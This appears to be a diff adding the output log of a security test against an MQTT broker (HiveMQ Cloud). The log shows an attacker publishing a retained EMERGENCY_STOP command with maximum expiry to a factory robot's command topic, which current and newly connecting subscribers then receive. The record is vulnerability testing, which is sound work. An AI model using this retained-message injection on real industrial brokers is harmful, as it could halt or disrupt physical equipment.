@@ -1,0 +1,36 @@
+======================================================================
+  Test A: Attacker publishes retained message with max expiry
+======================================================================
+  [2026-03-28T13:13:38.164244Z] Subscriber connected on 'factory/line1/robot1/cmd'
+  [2026-03-28T13:13:39.241366Z] Attacker published: retain=1, expiry=0xFFFFFFFF (~136 years)
+    Topic:   factory/line1/robot1/cmd
+    Payload: {"command": "EMERGENCY_STOP", "source": "attacker"}
+  [2026-03-28T13:13:41.510043Z] Current subscriber received:
+    Payload: {"command": "EMERGENCY_STOP", "source": "attacker"}
+    Retain:  False
+    Expiry:  259200 (3 days — capped from requested 0xFFFFFFFF)
+  [PASS] Current subscriber received the malicious command
+
+======================================================================
+  Test B: New device connects 5s later
+======================================================================
+  [2026-03-28T13:13:47.843531Z] New subscriber received retained message:
+    Payload: {"command": "EMERGENCY_STOP", "source": "attacker"}
+    Retain:  True
+    Expiry:  259200
+  [PASS] Retained malicious command persists after 5s
+
+======================================================================
+  SUMMARY
+======================================================================
+  Test A: PASS
+  Test B: PASS
+
+  [VULNERABILITY CONFIRMED]
+
+  Requested expiry: 0xFFFFFFFF (~136 years)
+  Actual expiry:    259200 seconds (3 days)
+  → HiveMQ Cloud caps Message Expiry at 3 days on free tier.
+  → The retained message still persists for 3 days, affecting all
+    current and future subscribers to the command topic.
+
